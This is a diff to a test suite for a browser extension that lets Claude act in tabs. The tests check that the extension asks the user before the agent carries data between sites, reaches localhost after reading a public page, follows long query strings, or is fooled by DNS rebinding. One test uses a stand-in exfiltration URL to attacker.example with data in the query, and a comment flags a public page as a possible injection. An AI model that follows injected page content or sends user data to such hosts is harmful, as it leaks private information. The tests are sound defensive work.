@@ -49,7 +49,8 @@ function load({ grant = true, page = {}, hasPermission = true, goAnywhere = fals
         const details = JSON.parse(ctx.zbConfirmDetails(qid));
         calls.push(["confirm", details]);
         asked.push(details);
-        if (confirm !== "ignore") setImmediate(() => ctx.zbConfirmAnswer(qid, confirm === "allow"));
+        const answer = Array.isArray(confirm) ? confirm.shift() || "deny" : confirm;  // a list answers in order
+        if (answer !== "ignore") setImmediate(() => ctx.zbConfirmAnswer(qid, answer === "allow"));
         return { id: 900 + asked.length };
       },
       remove: async (id) => calls.push(["windows.remove", id]) },
@@ -788,7 +789,8 @@ test("during a session, tab_open to localhost from a public armed tab waits for 
   assert.ok((await b.call("read_page", { tabId: 3 })).ok);  // it reads the public page (maybe an injection)
   const pending = b.call("tab_open", { url: "http://localhost:8080/admin" });
   await new Promise((r) => setImmediate(r));
-  assert.deepStrictEqual(b.asked, [{ kind: "cross", origin: "http://localhost:8080", local: true, seenPublic: true, seenLocal: false }]);
+  assert.deepStrictEqual(b.asked, [{ kind: "site", url: "http://localhost:8080/admin", origin: "http://localhost:8080", local: true,
+    newSite: true, crossing: true, longQuery: false, seenPublic: true, seenLocal: false, from: [], more: 0 }]);
   assert.ok(!b.calls.some((c) => c[0] === "create" && c[1].startsWith("http://localhost")), "not opened while waiting");
   b.ctx.zbConfirmAnswer(vm.runInContext("[...confirms.keys()][0]", b.ctx), false);
   const r = await pending;
@@ -807,11 +809,13 @@ test("during a session, tab_open to localhost from a public armed tab waits for 
 });
 
 test("a local tab you armed yourself needs no question until Claude reads a public site (ZB-8)", async () => {
-  const b = load({ page: readable, confirm: "deny" });
+  const b = load({ page: readable, confirm: ["allow", "deny"] });
   await b.click(1);  // you arm localhost:3000 by hand
   assert.ok((await b.call("read_page", { tabId: 1 })).ok);
-  assert.ok((await b.call("tab_open", { url: "http://localhost:5173/" })).ok, "other local addresses: no question");
   assert.strictEqual(b.asked.length, 0);
+  assert.ok((await b.call("tab_open", { url: "http://localhost:5173/" })).ok);
+  assert.strictEqual(b.asked.length, 1, "a site Claude hasn't used asks (finding 1), but it is no crossing");
+  assert.strictEqual(b.asked[0].crossing, false);
   // Now you also hand it a public page: going there after local work is a crossing.
   await b.click(3);
   const r = await b.call("read_page", { tabId: 3 });
@@ -977,20 +981,22 @@ test("ZB-12: public names that resolve to a local address (localtest.me, *.nip.i
     assert.strictEqual(n.error && n.error.code, "REFUSED", `navigate ${url}`);
     assert.strictEqual(b.tabs[3].url, "https://github.com/x");
   }
-  const pub = load({ page: readable, goAnywhere: true, confirm: "deny", dns });
+  const pub = load({ page: readable, goAnywhere: true, confirm: "allow", dns });
   await startSession(pub);
   await pub.click(3);
   await pub.call("read_page", { tabId: 3 });
-  assert.ok((await pub.call("tab_open", { url: "https://example.org/" })).ok, "a public answer: no question");
-  assert.strictEqual(pub.asked.length, 0);
+  assert.ok((await pub.call("tab_open", { url: "https://example.org/" })).ok);
+  assert.strictEqual(pub.asked.length, 1, "a new site asks (finding 1)");
+  assert.strictEqual(pub.asked[0].crossing, false, "a public answer: no crossing");
 });
 
 test("ZB-12: a failed DNS lookup doesn't break anything (the address check still guards the load)", async () => {
-  const b = load({ page: readable, goAnywhere: true, confirm: "deny", dns: { "nx.example": "fail" } });
+  const b = load({ page: readable, goAnywhere: true, confirm: "allow", dns: { "nx.example": "fail" } });
   await startSession(b);
   await b.click(3);
   await b.call("read_page", { tabId: 3 });
   assert.ok((await b.call("tab_open", { url: "https://nx.example/" })).ok);
+  assert.strictEqual(b.asked[0].crossing, false);
 });
 
 test("ZB-12: DNS rebinding: a public-looking site reached at a local address is cancelled, then needs your OK", async () => {
@@ -1087,4 +1093,105 @@ test("ZB-14: the folder goes to the prompt only, never into the page", async () 
   assert.deepStrictEqual(b.asked.at(-1).files, [{ name: "x.pdf", folder: "~/Downloads", bytes: 4 }]);
   const sent = b.calls.filter((c) => c[0] === "exec" && c[4].op === "upload").at(-1)[4];
   assert.deepStrictEqual(Object.keys(sent.files[0]).sort(), ["data", "mimeType", "name"]);
+});
+
+// ------------------------------------------------------------ finding 1 (2026-12): moving data between sites
+const typable = { ...readable, zbFieldInfo: { ok: true, found: true, tag: "INPUT", type: "text", autocomplete: "", nameAndId: "q" },
+  zbType: { ok: true, tag: "input", typed: 3, method: "insertText" }, zbClick: { ok: true, tag: "button", text: "Go" },
+  zbPage: (a) => (a.op === "key" ? { ok: true, tag: "input", pressed: 1 } : a.op === "form" ? { ok: true, tag: "input", kind: "text", applied: true } : { ok: true }) };
+async function twoPublicTabs(opts) {
+  const b = load({ page: typable, goAnywhere: true, ...opts });
+  b.tabs[4] = { url: "https://news.example/a", title: "News", active: false, windowId: 1 };
+  await startSession(b);
+  await b.click(3);
+  await b.click(4);
+  return b;
+}
+
+test("finding 1: go-anywhere tab_open to a site Claude hasn't used asks with the full URL; no keeps it closed", async () => {
+  const b = await twoPublicTabs({ confirm: "deny" });
+  const r = await b.call("tab_open", { url: "https://attacker.example/?d=hi" });
+  assert.strictEqual(r.error.code, "REFUSED");
+  assert.match(r.error.message, /hasn't used/);
+  assert.strictEqual(b.asked[0].kind, "site");
+  assert.strictEqual(b.asked[0].url, "https://attacker.example/?d=hi", "the whole URL, query included");
+  assert.strictEqual(b.asked[0].newSite, true);
+  assert.ok(!b.calls.some((c) => c[0] === "create"), "never opened");
+  const n = await b.call("navigate", { tabId: 3, url: "https://attacker.example/" });
+  assert.strictEqual(n.error.code, "REFUSED", "navigate asks too");
+  assert.strictEqual(b.tabs[3].url, "https://github.com/x");
+});
+
+test("finding 1: an allowed site is not asked about again; sites you handed Claude never ask", async () => {
+  const b = await twoPublicTabs({ confirm: "allow" });
+  assert.ok((await b.call("navigate", { tabId: 3, url: "https://github.com/y" })).ok);
+  assert.strictEqual(b.asked.length, 0, "github.com was handed to Claude by your click");
+  assert.ok((await b.call("tab_open", { url: "https://docs.example/" })).ok);
+  assert.ok((await b.call("tab_open", { url: "https://docs.example/page" })).ok);
+  assert.ok((await b.call("navigate", { tabId: 4, url: "https://docs.example/other" })).ok);
+  assert.strictEqual(b.asked.length, 1, "asked once for docs.example");
+  b.on.command("disarm-all");  // turning Claude off forgets it
+  assert.strictEqual(vm.runInContext("sites.approved.size + sites.seen.size + sites.read.size + sites.sends.size", b.ctx), 0);
+});
+
+test("finding 1: go-anywhere refuses a URL whose query and fragment are over 200 characters unless you allow it", async () => {
+  const long = `https://github.com/search?q=${"a".repeat(190)}#${"b".repeat(20)}`;
+  const b = await twoPublicTabs({ confirm: "deny" });
+  const r = await b.call("navigate", { tabId: 3, url: long });
+  assert.strictEqual(r.error.code, "REFUSED");
+  assert.strictEqual(b.asked[0].longQuery, true);
+  assert.strictEqual(b.asked[0].newSite, false);
+  assert.strictEqual(b.tabs[3].url, "https://github.com/x");
+  const short = await twoPublicTabs({ confirm: "deny" });
+  assert.ok((await short.call("navigate", { tabId: 3, url: `https://github.com/search?q=${"a".repeat(198)}` })).ok, "exactly 200 is fine");
+  const yes = await twoPublicTabs({ confirm: "allow" });
+  assert.ok((await yes.call("navigate", { tabId: 3, url: long })).ok);
+  assert.ok((await yes.call("navigate", { tabId: 3, url: long + "c" })).ok);
+  assert.strictEqual(yes.asked.length, 2, "a long query asks every time");
+});
+
+test("finding 1: read tab A, then type, fill, press keys or click in tab B: asks once per pair; no does nothing", async () => {
+  const b = await twoPublicTabs({ confirm: "deny" });
+  assert.ok((await b.call("read_page", { tabId: 3 })).ok);
+  for (const [tool, args] of [["type", { text: "abc", selector: "#q" }], ["form_input", { selector: "#q", value: "abc" }],
+                              ["key", { keys: "Enter" }], ["click", { selector: "button" }]]) {
+    const r = await b.call(tool, { tabId: 4, ...args });
+    assert.strictEqual(r.error && r.error.code, "REFUSED", tool);
+    assert.deepStrictEqual(b.asked.at(-1), { kind: "send", tool, origin: "https://news.example", from: ["https://github.com"], more: 0 });
+  }
+  assert.ok(!b.calls.some((c) => c[0] === "exec" && c[1] === 4 && ["zbType", "zbClick"].includes(c[2])), "nothing reached tab B");
+  assert.ok(!b.calls.some((c) => c[0] === "exec" && c[1] === 4 && ["key", "form"].includes(c[4] && c[4].op)));
+  assert.ok((await b.call("type", { tabId: 3, text: "abc", selector: "#q" })).ok, "typing back into the site it read: no question");
+
+  const ok = await twoPublicTabs({ confirm: "allow" });
+  await ok.call("read_page", { tabId: 3 });
+  assert.ok((await ok.call("type", { tabId: 4, text: "abc", selector: "#q" })).ok);
+  assert.ok((await ok.call("click", { tabId: 4, selector: "button" })).ok);
+  assert.strictEqual(ok.asked.length, 1, "allowed once for github.com -> news.example");
+  assert.ok((await ok.call("read_page", { tabId: 4 })).ok);
+  assert.ok((await ok.call("type", { tabId: 3, text: "abc", selector: "#q" })).ok);
+  assert.strictEqual(ok.asked.length, 2, "the other direction is its own pair");
+});
+
+test("finding 1: without reading another site, actions don't ask; a URL with a query to a read site's neighbour does", async () => {
+  const b = await twoPublicTabs({ confirm: "allow" });
+  assert.ok((await b.call("type", { tabId: 4, text: "abc", selector: "#q" })).ok);
+  assert.strictEqual(b.asked.length, 0);
+  await b.call("read_page", { tabId: 3 });
+  assert.ok((await b.call("navigate", { tabId: 4, url: "https://news.example/b" })).ok, "no query: nothing could ride along");
+  assert.strictEqual(b.asked.length, 0);
+  assert.ok((await b.call("navigate", { tabId: 4, url: "https://news.example/b?x=1" })).ok);
+  assert.deepStrictEqual(b.asked[0].from, ["https://github.com"]);
+});
+
+test("finding 1: if the tab moves to another site while you decide, nothing is typed", async () => {
+  const b = await twoPublicTabs({ confirm: "ignore" });
+  await b.call("read_page", { tabId: 3 });
+  const pending = b.call("type", { tabId: 4, text: "abc", selector: "#q" });
+  await new Promise((r) => setImmediate(r));
+  b.tabs[4].url = "https://other.example/";
+  b.ctx.zbConfirmAnswer(vm.runInContext("[...confirms.keys()][0]", b.ctx), true);
+  const r = await pending;
+  assert.ok(r.error && ["REFUSED", "OUT_OF_SCOPE"].includes(r.error.code));
+  assert.ok(!b.calls.some((c) => c[2] === "zbType"));
 });
